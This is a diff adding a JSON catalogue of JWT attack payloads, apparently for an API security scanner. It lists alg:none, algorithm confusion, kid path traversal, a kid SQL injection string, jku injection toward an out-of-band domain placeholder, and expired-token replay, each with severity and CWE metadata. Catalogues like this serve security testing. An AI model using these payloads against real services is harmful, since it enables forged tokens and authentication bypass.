@@ -1,0 +1,83 @@
+{
+  "category": "jwt",
+  "entries": [
+    {
+      "payload": "alg:none",
+      "kind": "header",
+      "technique": "none-algorithm",
+      "indicators": ["200 with forged claims"],
+      "severity": "critical",
+      "confidence": "firm",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "cwe": 347,
+      "tags": ["jwt", "alg-none"],
+      "provenance": [{"source": "curated", "ref": "PortSwigger - JWT attacks: Accepting arbitrary signatures (alg=none). Variants: none/None/NONE/nOnE, empty + non-empty signature"}]
+    },
+    {
+      "payload": "alg:HS256 signed with the RS256 public key",
+      "kind": "header",
+      "technique": "algorithm-confusion",
+      "indicators": ["200 with forged claims"],
+      "severity": "critical",
+      "confidence": "firm",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "cwe": 347,
+      "tags": ["jwt", "algorithm-confusion", "rs256-hs256"],
+      "provenance": [{"source": "curated", "ref": "PortSwigger - JWT algorithm confusion; requires public key (often at /jwks.json or /.well-known/jwks.json)"}]
+    },
+    {
+      "payload": "kid: ../../../../dev/null",
+      "kind": "header",
+      "technique": "kid-path-traversal",
+      "indicators": ["signature verifies against empty/null key"],
+      "severity": "high",
+      "confidence": "tentative",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "cwe": 22,
+      "tags": ["jwt", "kid"],
+      "provenance": [{"source": "curated", "ref": "PortSwigger - JWT header parameter injection (kid)"}]
+    },
+    {
+      "payload": "kid: aaa' UNION SELECT 'secret",
+      "kind": "header",
+      "technique": "kid-sql-injection",
+      "indicators": ["signature verifies against injected value"],
+      "severity": "high",
+      "confidence": "tentative",
+      "mode": "aggressive",
+      "owasp": "API2:2023",
+      "cwe": 89,
+      "tags": ["jwt", "kid", "sqli"],
+      "provenance": [{"source": "curated", "ref": "HackTricks - JWT kid SQL injection"}]
+    },
+    {
+      "payload": "jku: https://{{OOB_DOMAIN}}/jwks.json",
+      "kind": "header",
+      "technique": "jku-header-injection",
+      "indicators": ["server fetches attacker JWKS"],
+      "severity": "high",
+      "confidence": "tentative",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "cwe": 347,
+      "tags": ["jwt", "jku"],
+      "provenance": [{"source": "curated", "ref": "PortSwigger - JWKS spoofing via jku header"}]
+    },
+    {
+      "payload": "expired token replayed",
+      "kind": "header",
+      "technique": "expiry-not-enforced",
+      "indicators": ["200 after exp passed"],
+      "severity": "medium",
+      "confidence": "firm",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "cwe": 613,
+      "tags": ["jwt", "expiry"],
+      "provenance": [{"source": "curated", "ref": "OWASP WSTG-SESS - token expiry"}]
+    }
+  ]
+}
